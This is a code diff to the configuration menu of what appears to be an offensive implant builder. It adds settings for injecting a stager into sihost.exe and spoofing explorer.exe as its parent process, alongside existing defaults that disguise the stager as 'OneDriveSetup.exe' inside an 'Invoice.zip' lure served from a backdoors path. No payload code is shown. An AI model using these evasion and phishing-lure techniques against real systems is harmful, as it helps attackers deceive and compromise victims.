@@ -46,6 +46,9 @@ DEFAULT_CONFIG = {
     # ZIP embed
     "zip_stager_name": "OneDriveSetup.exe",
     "zip_filename":    "Invoice.zip",
+    # Stager injection
+    "stager_inject_target": r"C:\Windows\System32\sihost.exe",
+    "stager_ppid_proc":     "explorer.exe",
 }
 
 # ── Persistence ───────────────────────────────────────────────────────────────────
@@ -111,8 +114,10 @@ def show_config(cfg: dict):
         ("Stager File",  cfg.get("stager_filename", "OneDriveSetup.exe"), "filename served from station"),
         ("Stager URL",   cfg.get("stager_url", ""),      "derived: station/backdoors/stagers/<filename>"),
         ("Implant File", cfg.get("implant_filename", "ActivityReport"), "implant output filename"),
-        ("ZIP Filename", cfg.get("zip_filename", "Invoice.zip"),         "output ZIP file"),
-        ("ZIP Stager",   cfg.get("zip_stager_name", "OneDriveSetup.exe"), "stager name inside the ZIP"),
+        ("ZIP Filename",    cfg.get("zip_filename",         "Invoice.zip"),                          "output ZIP file"),
+        ("ZIP Stager",      cfg.get("zip_stager_name",      "OneDriveSetup.exe"),                    "stager name inside the ZIP"),
+        ("Inject Target",   cfg.get("stager_inject_target", r"C:\Windows\System32\sihost.exe"),      "process spawned for injection"),
+        ("PPID Spoof",      cfg.get("stager_ppid_proc",     "explorer.exe"),                         "process to spoof as parent"),
     ]
     for name, val, note in fields:
         note_str = f"  {grey(note)}" if note else ""
@@ -146,6 +151,10 @@ def edit_config(cfg: dict) -> dict:
     print(grey("\n  ZIP packaging:"))
     cfg["zip_filename"]    = prompt("ZIP output filename     ", cfg.get("zip_filename",    "Invoice.zip"))
     cfg["zip_stager_name"] = prompt("Stager name inside ZIP  ", cfg.get("zip_stager_name", "OneDriveSetup.exe"))
+
+    print(grey("\n  Stager injection:"))
+    cfg["stager_inject_target"] = prompt("Inject target process   ", cfg.get("stager_inject_target", r"C:\Windows\System32\sihost.exe"))
+    cfg["stager_ppid_proc"]     = prompt("PPID spoof process      ", cfg.get("stager_ppid_proc",     "explorer.exe"))
 
 
     save_config(cfg)
